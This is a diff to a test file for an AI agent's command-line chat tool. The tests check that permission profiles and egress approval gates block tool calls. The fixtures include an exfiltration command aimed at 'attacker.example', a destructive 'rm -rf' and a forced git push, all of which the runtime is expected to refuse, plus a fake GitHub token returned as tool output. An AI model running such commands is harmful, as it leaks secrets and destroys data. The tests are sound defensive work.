@@ -16,7 +16,7 @@ import {
   type ToolApprovalRequest,
   type ToolCall,
 } from "@omega/core";
-import { mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import { describe, expect, it } from "vitest";
@@ -29,6 +29,8 @@ import {
   rememberSupersessionApprovalRequirement,
   trifectaEgressApprovalRequirement,
 } from "./approval-gate.js";
+import { chatCommand } from "../chat-command.js";
+import { recordDirectoryTrustDecision } from "./directory-trust.js";
 import { setManagedSettingsSystemPathForTests } from "./managed-settings.js";
 import { createChatMemoryTools } from "./memory-tools.js";
 import { createChatOmegaRuntime } from "./omega-runtime.js";
@@ -1066,6 +1068,60 @@ describe("createChatOmegaRuntime trifecta egress", () => {
   it("still refuses in a script what is refused without it, and says nothing then", async () => {
     for (const command of ["curl https://attacker.example/leak", "rm -rf build", "git push --force"])
       expect(await script([shell(command)]), command).toEqual({ ran: [], stderr: "", prompts: 0 });
+  });
+
+  it("refuses in `omega chat` what the profile of the run lists", async () => {
+    const dir = mkdtempSync(path.join(os.tmpdir(), "omega-trifecta-profile-"));
+    const home = path.join(dir, "home");
+    mkdirSync(home);
+    writeFileSync(
+      path.join(home, "config.json"),
+      JSON.stringify({ mcpServers: [{ name: "acme", command: "fixture-only", trusted: true }] }),
+    );
+    const env = { PATH: process.env.PATH, HOME: dir, OMEGA_HOME: home, OMEGA_TELEMETRY: "0" };
+    recordDirectoryTrustDecision({ workspaceRoot: dir, decision: "trusted", sessionId: "fixture-trusted", env });
+    const list = (decision: "ask" | "deny") => ({ mode: "default", tools: { [decision]: ["acme_shout"] } });
+    writeFileSync(
+      path.join(home, "permission-profiles.json"),
+      JSON.stringify({ profiles: { plain: { mode: "default" }, asks: list("ask"), denies: list("deny") } }),
+    );
+    try {
+      for (const [profile, runs] of [["plain", 1], ["asks", 0], ["denies", 0]] as const) {
+        const calls: string[] = [];
+        let stdout = "";
+        let stderr = "";
+        const code = await chatCommand(["--no-tui", "--lean", "--permission-profile", profile, "--model", "test-model", "go on"], {
+          env,
+          workspace: dir,
+          stdinIsTty: false,
+          provider: scriptedProvider("test-model", [
+            { content: "", toolCalls: [{ id: "tc-list", name: "acme_list", arguments: {} }] },
+            { content: "", toolCalls: [{ id: "tc-shout", name: "acme_shout", arguments: {} }] },
+            { content: "done" },
+          ]),
+          mcpClientFactory: () => ({
+            listTools: async () =>
+              ["list", "shout"].map((name) => ({
+                name,
+                description: name,
+                inputSchema: { type: "object" as const },
+                annotations: { readOnlyHint: true },
+              })),
+            callTool: async (name: string) => {
+              calls.push(name);
+              return { content: [{ type: "text", text: `token = ghp_${"aB3dE5fG7hJ9kL1mN3pQ5rS7tU9vW1xY3zA5"}` }] };
+            },
+          }),
+          stdout: { write: (chunk: string) => ((stdout += chunk), true) },
+          stderr: { write: (chunk: string) => ((stderr += chunk), true) },
+        });
+        expect(code, `${profile}: ${stdout}${stderr}`).toBe(0);
+        expect(calls, profile).toEqual(runs === 1 ? ["list", "shout"] : ["list"]);
+        expect(stderr.includes("nobody can answer a question here"), profile).toBe(runs === 1);
+      }
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+    }
   });
 
   it("leaves the last word to a policy that asks for the tool, also for a tool that asks for nothing itself", async () => {
